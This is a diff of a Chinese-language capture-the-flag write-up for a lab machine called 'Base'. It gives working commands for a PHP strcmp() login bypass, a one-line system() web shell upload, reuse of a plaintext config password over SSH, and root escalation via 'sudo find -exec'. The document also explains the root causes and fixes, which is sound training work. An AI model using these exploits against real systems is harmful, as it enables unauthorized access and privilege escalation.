@@ -1,153 +1,218 @@
 # Base — Writeup
 
-## 目标与范围
-
-本题从靶机初始状态开始，完成一条完整的 Linux 主机攻击链。
-
-攻击路径：
-
-1. 侦察 HTTP 与 SSH 服务；
-2. 发现公开登录目录和 Vim 交换文件；
-3. 利用 PHP 7.2 的 `strcmp()` 数组参数行为绕过认证；
-4. 上传 PHP 文件并取得 `www-data` 执行上下文；
-5. 从应用配置中发现凭据复用；
-6. 通过 SSH 登录本地用户 john，读取 User Flag；
-7. 利用 sudo 授权的 GNU `find` 提升至 root，读取 Root Flag。
-
-本题包含 User Flag 和 Root Flag 两个阶段。
-
 ## 1. 侦察目标服务
 
-枚举目标 TCP 服务：
+本题从靶机初始状态开始。将 `TARGET_IP` 替换为当前实例的靶机 IP：
 
-```bash
-$ nmap -sC -sV -p- <TARGET>
-```
+~~~bash
+$ TARGET_IP=10.10.10.10
+$ TARGET="http://$TARGET_IP"
+$ nmap -sC -sV -p- "$TARGET_IP"
+PORT   STATE SERVICE
+22/tcp open  ssh
+80/tcp open  http
+~~~
 
-确认 HTTP 与 SSH 服务后，先检查 Web 站点：
+访问 Web 服务并检查登录目录：
 
-```bash
-$ curl -i http://<TARGET>/
-$ curl -i http://<TARGET>/login/
-```
+~~~bash
+$ curl -i "$TARGET/"
+HTTP/1.1 200 OK
+$ curl -i "$TARGET/login/"
+HTTP/1.1 200 OK
+Index of /login/
+login.php
+config.php
+login.php.swp
+~~~
 
-登录目录的 Apache 列表暴露了 `login.php`、`config.php` 和 `login.php.swp`。下载 Vim 交换文件并恢复其中的登录逻辑：
+响应头也会暴露 PHP 运行时版本：
 
-```bash
-$ curl -fsS -o login.php.swp http://<TARGET>/login/login.php.swp
-$ strings login.php.swp
-```
+~~~bash
+$ curl -sSI "$TARGET/login/login.php" | grep -i '^X-Powered-By:'
+~~~
 
-## 2. PHP 7.2 认证绕过
+确认目标使用 PHP 7.2 后，继续检查登录目录中公开的 Vim 交换文件。
 
-恢复的登录代码使用 `strcmp()` 比较用户名和密码，并通过宽松比较 `== 0` 判断结果。
+## 2. 恢复登录处理逻辑
 
-```php
-if (strcmp($username, $_POST['username']) == 0) {
-    if (strcmp($password, $_POST['password']) == 0) {
-        $_SESSION['user_id'] = 1;
-        header("Location: /upload.php");
-        exit;
+下载 `login.php.swp`。该 Vim swap file 中的字符串顺序与源文件行序相反，使用 `tac` 还原：
+
+~~~bash
+$ curl -fsS -o login.php.swp "$TARGET/login/login.php.swp"
+$ strings login.php.swp | tac
+<?php
+session_start();
+if (!empty($_POST['username']) && !empty($_POST['password'])) {
+    require('config.php');
+    if (strcmp($username, $_POST['username']) == 0) {
+        if (strcmp($password, $_POST['password']) == 0) {
+            $_SESSION['user_id'] = 1;
+            header("Location: /upload.php");
+            exit;
+        }
     }
 }
-```
+~~~
 
-PHP 7.2 中，`strcmp()` 收到数组参数时会产生警告并返回 `NULL`。由于代码使用宽松比较，`NULL == 0` 为真。应用又没有验证参数必须为字符串，因此可以用数组参数绕过认证。
+这里有两个重要事实：
 
-在 Burp Repeater 中提交：
+- `strcmp()` 的参数应为字符串，但代码没有检查 `$_POST['username']` 和 `$_POST['password']` 的类型。
+- 比较结果使用宽松比较 `== 0`，而不是严格比较。
 
-```http
-username[]=admin&password[]=anything
-```
+## 3. 绕过认证并上传 PHP 文件
 
-登录成功后，应用创建 Session 并重定向到 `/upload.php`。
+PHP 7.2 中，内部函数收到不符合预期的参数类型时通常会发出 warning 并返回 `NULL`。`strcmp()` 收到数组参数时会触发这一行为；`NULL == 0` 在宽松比较中成立。
 
-## 3. 上传 PHP 文件并取得 Web 执行上下文
+让 PHP 将两个字段解析成数组，并保存登录 Session Cookie：
 
-文件上传处理程序没有验证扩展名、MIME 类型或文件内容，上传文件被保存到 Web 根目录下的 `/_uploaded/`，并由 Apache 解释执行。
+~~~bash
+$ curl -i -c cookies.txt -b cookies.txt \
+    --data-urlencode 'username[]=admin' \
+    --data-urlencode 'password[]=anything' \
+    "$TARGET/login/login.php"
+HTTP/1.1 302 Found
+Location: /upload.php
+~~~
 
-创建实验用 PHP 命令执行文件：
+使用同一个 Cookie 访问上传页面：
 
-```php
+~~~bash
+$ curl -i -b cookies.txt "$TARGET/upload.php"
+HTTP/1.1 200 OK
+~~~
+
+创建一个通过 HTTP 参数执行系统命令的 PHP 文件，并通过页面使用的 `upload` 字段上传：
+
+~~~bash
+$ cat > shell.php <<'PHP'
+<?php echo system($_REQUEST['cmd']); ?>
+PHP
+$ curl -i -b cookies.txt \
+    -F 'upload=@shell.php;type=application/x-php' \
+    "$TARGET/upload.php"
+HTTP/1.1 200 OK
+Your file has been uploaded successfully.
+~~~
+
+上传成功响应没有直接给出文件 URL。使用包含较完整路径字典的目录枚举，定位新文件所在的公开目录：
+
+~~~bash
+$ gobuster dir -u "$TARGET" -w /usr/share/wordlists/dirb/big.txt
+/_uploaded/ (Status: 200)
+~~~
+
+请求上传文件，确认它确实由 Apache/PHP 执行，并检查执行身份：
+
+~~~bash
+$ curl -fsS --get --data-urlencode 'cmd=id -un' \
+    "$TARGET/_uploaded/shell.php"
+www-data
+~~~
+
+这一步确认获得的是 Web 服务执行上下文，而不是单纯的文件上传能力。
+
+## 4. 获取 User Flag
+
+当前镜像中 `/home/john` 的权限为 `0755`，`user.txt` 的权限为 `0644`，所以 `www-data` 可以读取该文件：
+
+~~~bash
+$ curl -fsS --get --data-urlencode 'cmd=cat /home/john/user.txt' \
+    "$TARGET/_uploaded/shell.php"
+TTP{...}
+~~~
+
+提交当前实例实际返回的完整 User Flag。`TTP{...}` 仅为占位符。
+
+## 5. 发现本地账户与凭据复用
+
+通过同一个 Web 执行点读取应用配置文件：
+
+~~~bash
+$ curl -fsS --get --data-urlencode 'cmd=cat /var/www/html/login/config.php' \
+    "$TARGET/_uploaded/shell.php"
 <?php
-echo system($_REQUEST['cmd']);
-?>
-```
+$username = "admin";
+$password = "thisisagoodpassword";
+~~~
 
-通过上传表单上传后，验证命令执行身份：
+应用配置中的密码也被本地账户复用。通过系统账户数据库确认对应账户：
 
-```bash
-$ curl -i 'http://<TARGET>/_uploaded/shell.php?cmd=id'
-```
+~~~bash
+$ curl -fsS --get --data-urlencode 'cmd=getent passwd john' \
+    "$TARGET/_uploaded/shell.php"
+john:x:1000:1000::/home/john:/bin/bash
+~~~
 
-结果显示执行身份为 `www-data`。
+使用发现的凭据通过 SSH 登录：
 
-## 4. 从 Web 配置发现凭据
+~~~bash
+$ ssh john@$TARGET_IP
+john@10.10.10.10's password: thisisagoodpassword
+john@base:~$ id -un
+john
+~~~
 
-使用上传文件读取应用登录配置：
+## 6. 枚举 sudo 权限并取得 Root Flag
 
-```bash
-$ curl -fsS 'http://<TARGET>/_uploaded/shell.php?cmd=cat%20/var/www/html/login/config.php'
-```
+检查 `john` 的 sudo 授权。该规则需要输入 `john` 的密码，并没有配置 `NOPASSWD`：
 
-配置文件中保存了应用用户名和密码。继续枚举本地用户与服务，发现本地账户 john 复用了该密码。
-
-这一步体现了凭据复用风险：Web 应用凭据并不应该与操作系统账户共享。即使应用认证绕过只取得 Web 服务权限，配置文件中的口令仍可能成为跨越到 SSH 用户边界的入口。
-
-## 5. SSH 登录并读取 User Flag
-
-使用发现的密码通过 SSH 登录 john：
-
-```bash
-$ ssh john@<TARGET>
-```
-
-确认当前身份并读取 User Flag：
-
-```bash
-john@base:~$ id
-john@base:~$ cat /home/john/user.txt
-```
-
-提交 User Flag。
-
-## 6. 检查 sudo 权限
-
-检查 john 被允许执行的命令：
-
-```bash
+~~~bash
 john@base:~$ sudo -l
-```
+[sudo] password for john:
+User john may run the following commands on base:
+    (root) /usr/bin/find
+~~~
 
-输出显示 john 可以通过 sudo 以 root 身份运行：
+`find` 的 `-exec` 选项可以执行外部命令。由于 sudo 允许 `john` 以 root 身份运行 `/usr/bin/find`，可以通过该选项执行一个 root shell 命令：
 
-```text
-(root) /usr/bin/find
-```
+~~~bash
+john@base:~$ sudo /usr/bin/find / -maxdepth 0 -exec /bin/sh -p -c 'id -u; cat /root/root.txt' \; -quit
+[sudo] password for john:
+0
+TTP{...}
+~~~
 
-GNU `find` 的 `-exec` 选项可以执行外部命令。如果允许用户以 root 身份运行 find，就可能利用它执行具有 root 权限的 Shell。
-
-## 7. 利用 sudo find 获取 Root Flag
-
-使用 find 的 `-exec` 执行 Shell：
-
-```bash
-john@base:~$ sudo /usr/bin/find . -exec /bin/sh -p \\; -quit
-```
-
-验证权限并读取 Root Flag：
-
-```bash
-root# id
-root# cat /root/root.txt
-```
-
-确认有效 UID 为 0 后，提交完整 Root Flag。
+输出中的 `0` 表明命令在 UID 0 的上下文中执行。随后显示的是当前实例的 Root Flag；提交实际返回的完整值。
 
 ## 漏洞根因与修复
 
-- **信息暴露**：关闭不必要的 Apache 目录列表，并从 Web 根目录移除 Vim Swap、备份文件和源码副本。
-- **认证绕过**：对输入执行严格类型验证，避免将数组传给字符串比较函数；使用严格比较，不依赖 PHP 旧版本的错误类型转换行为。
-- **不安全文件上传**：对上传内容实施允许列表验证，将文件存储在 Web 根目录之外，并禁止上传目录执行 PHP。
-- **凭据复用**：Web 应用账户与操作系统账户使用独立的高熵凭据；配置文件权限应限制为应用所需的最小范围。
-- **sudo 授权过宽**：不要向普通用户授予可通过 `-exec` 执行任意命令的 GNU find sudo 权限。应移除该授权，改用功能受限的专用管理程序。
+### 认证绕过
+
+- 登录处理程序未验证用户名和密码参数必须为字符串。
+- `strcmp()` 在参数类型错误时会产生 warning 并返回 `NULL`。
+- 调用方使用 `== 0`，使 `NULL` 被当作匹配结果。
+- 应使用 `is_string()` 等方式验证输入类型，并采用严格比较；对认证失败应显式处理异常或错误。
+
+### 源码与备份文件暴露
+
+Apache 对登录目录启用了目录列表，目录中还保留了 Vim swap file。应关闭不必要的目录列表，并从 Web 根目录移除编辑器临时文件和源码备份。
+
+### 不安全文件上传
+
+上传处理程序只检查上传错误，并将文件移动到 Web 根目录下的目录，没有对扩展名、MIME 类型或文件内容实施白名单校验。应将上传文件存储在 Web 根目录之外，验证文件内容，并禁止上传目录执行脚本。
+
+### 凭据复用
+
+Web 应用配置中的密码与本地账户 `john` 相同。应使用独立的随机凭据和专用服务账户，避免 Web 配置泄露直接转化为系统账户访问。
+
+### sudo 与 find
+
+`john` 被允许以 root 身份运行 `find`，而 `find -exec` 能执行任意外部命令。应移除该 sudo 授权，或改为只能执行固定参数、固定脚本的受限操作。
+
+## 当前镜像与原题公开资料的差异
+
+当前 Lab 使用真实 PHP 7.2、Apache、OpenSSH、sudo 和 GNU `find`，并保留真实的 PHP Session、multipart 上传、`move_uploaded_file()` 与 `system()` 执行行为。原题应用没有公开的官方源码仓库；当前实现根据公开页面、Vim swap 行为和公开 Writeup 独立重建。
+
+当前镜像中 `/home/john` 为 `0755`、`user.txt` 为 `0644`，因此 Web 服务账户可以读取 User Flag。部分原题公开 Writeup 描述了不同的文件权限，并在 SSH 登录后读取 User Flag；请以当前镜像的实际权限为准。
+
+自动化验收使用 HTTP 命令输出验证 Web 执行上下文，不要求反向 Shell。上传文件仍由真实 Apache/PHP 服务执行。
+
+## 参考资料
+
+- CyberAlp0，*HTB Labs — Tier 2 — Base Machine Walkthrough*：https://www.cyberskii.com/en/blog/htb-labs-tier-2-base-machine-walkthrough-by-cyberalp0
+- PHP Manual，*strcmp*：https://www.php.net/manual/en/function.strcmp.php
+- PHP Manual，*Internal (built-in) functions*：https://www.php.net/manual/en/functions.internal.php
+- PHP RFC，*Consistent type errors for internal functions*：https://wiki.php.net/rfc/consistent_type_errors
+- GNU Findutils Manual：https://www.gnu.org/software/findutils/manual/html_mono/find.html
+- GTFOBins，*find*：https://gtfobins.github.io/gtfobins/find/#sudo
